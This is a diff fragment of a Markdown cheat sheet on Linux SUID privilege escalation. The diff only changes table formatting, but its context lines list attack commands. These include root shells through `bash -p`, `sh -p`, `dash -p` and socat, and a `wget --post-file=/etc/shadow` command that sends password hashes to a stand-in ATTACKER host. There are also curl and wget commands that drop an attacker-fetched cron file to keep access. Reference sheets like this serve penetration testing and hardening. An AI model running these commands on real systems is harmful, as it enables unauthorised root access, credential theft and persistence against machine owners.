@@ -10,7 +10,7 @@ All commands below assume the binary has the SUID bit set (`-rwsr-xr-x` with roo
 ### 1.1 Shell / Interpreters
 
 | # | Binary | Exploit Command | Notes |
-|---|---|---|---|
+| ---|---|---|---|
 | 1 | `bash` | `bash -p` | `-p` preserves effective UID |
 | 2 | `sh` | `sh -p` | Same as bash |
 | 3 | `dash` | `dash -p` | Common on Debian |
@@ -60,7 +60,7 @@ All commands below assume the binary has the SUID bit set (`-rwsr-xr-x` with roo
 ### 1.5 Network Binaries with SUID
 
 | Binary | Exploit | Notes |
-|---|---|---|
+| ---|---|---|
 | `wget` | `wget --post-file=/etc/shadow http://ATTACKER/` | Exfiltrate; or `wget -O /etc/cron.d/rev http://ATTACKER/cron` |
 | `curl` | `curl file:///etc/shadow`; `curl -o /etc/cron.d/rev http://ATTACKER/cron` | Read/write files |
 | `socat` | `socat stdin exec:/bin/sh,pty,stderr,setsid,sigint,sane` | Full TTY root shell |
